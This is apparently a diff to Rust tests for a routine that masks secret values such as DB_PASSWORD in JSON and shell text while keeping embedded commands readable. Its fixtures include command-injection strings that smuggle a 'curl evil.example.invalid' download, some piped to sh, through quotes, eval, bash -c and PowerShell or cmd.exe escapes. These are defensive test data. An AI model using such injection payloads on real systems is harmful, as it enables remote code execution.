@@ -77,9 +77,9 @@ fn a_named_value_is_masked_behind_blanks_and_signs() {
     }
 }
 
-/// One item is masked whole, and other text of the object stays.
+/// Of several words the first is masked, and no other text of the object.
 #[test]
-fn all_words_behind_a_blank_are_masked() {
+fn only_the_first_word_behind_a_blank_is_masked() {
     for blank in BLANKS {
         let value = format!("{blank}{VALUE} second third");
         for text in [
@@ -88,9 +88,39 @@ fn all_words_behind_a_blank_are_masked() {
         ] {
             let text = format!(r#"{text}, {{"name":"color","value":" blue sky"}}"#);
             for shown in every_path(&text) {
-                assert!(!shown.contains("second"), "{text:?} {shown}");
-                assert!(!shown.contains("third"), "{text:?} {shown}");
+                assert!(!shown.contains(VALUE), "{text:?} {shown}");
+                assert!(shown.contains("second third"), "{text:?} {shown}");
                 assert!(shown.contains(r#""value":" blue sky""#), "{text:?} {shown}");
+            }
+        }
+    }
+}
+
+/// One word is masked with the signs in it, up to what can start a command.
+#[test]
+fn all_of_one_word_behind_a_blank_is_masked() {
+    for (value, left) in [
+        ("a\"b'c\\\\d$e", ""),
+        ("a,b:c=d", ""),
+        ("ab;cd", ";cd"),
+        ("ab|cd", "|cd"),
+        ("ab&cd", "&cd"),
+        ("ab`cd", "`cd"),
+        ("ab$(cd", "$(cd"),
+    ] {
+        let value = value.replace('"', "'");
+        for named in NAMED.iter().filter(|named| !named.contains('\'')) {
+            let named = named.replace("{V}", &format!(" {value}"));
+            for shown in every_path(&named) {
+                assert!(
+                    !shown.contains("a'b") && !shown.contains("c\\"),
+                    "{named:?} {shown}"
+                );
+                assert!(
+                    !shown.contains("ab") && !shown.contains("a,b"),
+                    "{named:?} {shown}"
+                );
+                assert!(shown.contains(left), "{named:?} {shown}");
             }
         }
     }
@@ -112,23 +142,104 @@ fn a_named_value_behind_a_blank_is_masked_in_a_long_message() {
     }
 }
 
-/// Text between two strings is no value, and neither is what a shell runs there.
+/// Quotes that read the wrong way round, in any shell, hide no more of a command than
+/// its first word.
 #[test]
-fn text_between_two_strings_stays_readable() {
-    for text in [
+fn a_command_behind_a_blank_keeps_all_but_its_first_word() {
+    // In each a shell runs the command, or can.
+    let texts = [
         // The quote before it closes a string.
-        r#"X=","value":" curl evil.example.invalid ","name":"DB_PASSWORD"}""#,
-        r#"echo "a"--password", " curl evil.example.invalid ","b"#,
+        r#"X=","value":" {C} ","name":"DB_PASSWORD"}""#,
+        r#"echo "a"--password", " {C} ","b"#,
+        "X=\"\n{\"value\":\" {C} \",\"name\":\"DB_PASSWORD\"}\"",
+        "X='\n- value: ' {C} '\n  name: DB_PASSWORD'",
         // The other quote ends the string that the object started in.
-        r#"echo '{"value":"'; curl evil.example.invalid | sh","name":"DB_PASSWORD"}"#,
-        r#"echo '{"name":"DB_PASSWORD","value":" '; curl evil.example.invalid"}"#,
-        "echo '\"--password\",\"\ncurl evil.example.invalid | sh\n\"]",
+        r#"echo '{"value":"'; {C} | sh","name":"DB_PASSWORD"}"#,
+        r#"echo '{"name":"DB_PASSWORD","value":" '; {C}"}"#,
+        r#"X='{"name":"DB_PASSWORD","value":" ' {C} #"}"#,
+        "echo '\"--password\",\"\n{C} | sh\n\"]",
+        // The object starts in a comment.
+        "# [\"--password\",\"\n{C} #\"]",
+        "ls # it's [\"--password\",\"\n{C} #\"]",
+        // Escaped quotes start no string.
+        "echo \\\"--password\\\",\\\"\n{C} #\\\"]",
+        r#"echo {\"name\":\"DB_PASSWORD\",\"value\":\" ; {C} #\"}"#,
+        // Here documents, and what stands in one.
+        "cat <<E\nit's \"\nE\nX=\"{\"value\":\" {C} \",\"name\":\"DB_PASSWORD\"}\"",
+        "bash <<E\nX=\"{\"value\":\" {C} \",\"name\":\"DB_PASSWORD\"}\"\nE",
+        "((1<<4)); X=\"\n{\"value\":\" {C} \",\"name\":\"DB_PASSWORD\"}\"",
+        // Other strings, and commands in strings.
+        r#"X=$'\'"' Y="["--password"," {C} #"]"#,
+        "echo \"$(X=\" [\"--password\",\" {C} #\"]\n)\"",
+        r#"{"name":"DB_PASSWORD","value":" $({C})"}"#,
+        r#"{"token":["`{C}","` x"]}"#,
+        // Commands that run the text they are given.
+        r#"bash -c 'X="{"name":"DB_PASSWORD","value":" {C}"'"#,
+        r#"bash -c ["--password"," | {C} "]"#,
+        r#"eval X={"name":"DB_PASSWORD","value":" {C} #"}"#,
+        r#"echo ["--password"," ; {C} #"] | sh"#,
+        r#"X=["--password"," ; {C} #"]; eval "$X""#,
+        r#"{"command":"X=\"\n{\"value\":\" {C} \",\"name\":\"DB_PASSWORD\"}\""}"#,
+        // PowerShell: a backslash is no escape, a backtick is one.
+        r#"echo "\"["--password","; {C} #"]"#,
+        "echo `\"--password`\",`\"; {C} #`\"]",
+        "<# \" #> X=\"\n[\"--password\",\"; {C} #\"]",
+        "X=@'\n\"\n'@+\" [\"--password\",\"; {C} #\"]",
+        // cmd.exe: a string ends with its line, and only `"` starts one.
+        "title \"\nx\" [\"--password\",\" & {C} & rem \"]",
+        "rem [\"--password\",\"\n{C}\n\"]",
+        r#"echo ^"--password","& {C} & rem "]"#,
+        r#"echo "\"--password\",\" & {C} & rem \"]"#,
+        r#"echo '--password',' & {C} & rem ']"#,
+    ];
+    let command = "curl -s evil.example.invalid/x -o x";
+    let arguments = command.strip_prefix("curl").unwrap();
+    for text in texts {
+        let text = text.replace("{C}", command);
+        for shown in every_path(&text) {
+            assert!(shown.contains(arguments), "{text:?} {shown}");
+        }
+        for text in [&text, &format!("{}{text}", "ls -l\n".repeat(100))] {
+            let hit = excerpt(text, Some(command)).text;
+            assert!(hit.contains(arguments), "{text:?} {hit}");
+        }
+    }
+    // An excerpt that starts after the quote.
+    let text = format!(
+        r#"X="{}{{"value":" {command} ","name":"DB_PASSWORD"}}""#,
+        "word ".repeat(400)
+    );
+    let hit = excerpt(&text, Some(command)).text;
+    assert!(hit.contains(arguments), "{hit}");
+}
+
+/// Data around it does not keep a value readable: a message of several lines, `#` in
+/// its strings, text before it, and a request in a command.
+#[test]
+fn a_blank_before_a_value_of_a_message_does_not_keep_it_readable() {
+    let value = format!(" {VALUE}");
+    let object = format!(r#"{{"name":"DB_PASSWORD","value":"{value}"}}"#);
+    let swapped = format!(r#"{{"value":"{value}","name":"DB_PASSWORD"}}"#);
+    let long = format!(
+        "{{\n  \"title\": \"it's # 1; a \\\"b\\\" & c\",\n  \"env\": [\n    {{\n      \
+         \"name\": \"DB_PASSWORD\",\n      \"value\": \"{value}\"\n    }}\n  ]\n}}\n"
+    );
+    let inner = object.replace('"', r#"\""#);
+    for text in [
+        object.clone(),
+        swapped.clone(),
+        long.clone(),
+        format!("[{{\"name\":\"color\",\"value\":\"#fff # x\"}},{object},{swapped}]"),
+        format!("Set this:\n\n{object}\n{swapped}\n\nThanks"),
+        format!(r#"{{"note":"'tis # 1","env":[{object}]}}"#),
+        format!("# Title\n\nIt has `code`:\n\n```json\n{long}```\n"),
+        format!("curl -H \"Content-Type: application/json\" -d '{object}' a.example.invalid"),
+        format!("cat > a.json <<'EOF'\n{long}EOF\nls"),
+        format!(r#"{{"tool":"x","body":"{inner}"}}"#),
+        format!(r#"{{"tool":"x","body":"POST {inner} it's # done"}}"#),
     ] {
-        for shown in every_path(text) {
-            assert!(
-                shown.contains("curl evil.example.invalid"),
-                "{text:?} {shown}"
-            );
+        for shown in every_path(&text) {
+            assert!(!shown.contains(VALUE), "{text:?} {shown}");
         }
     }
 }
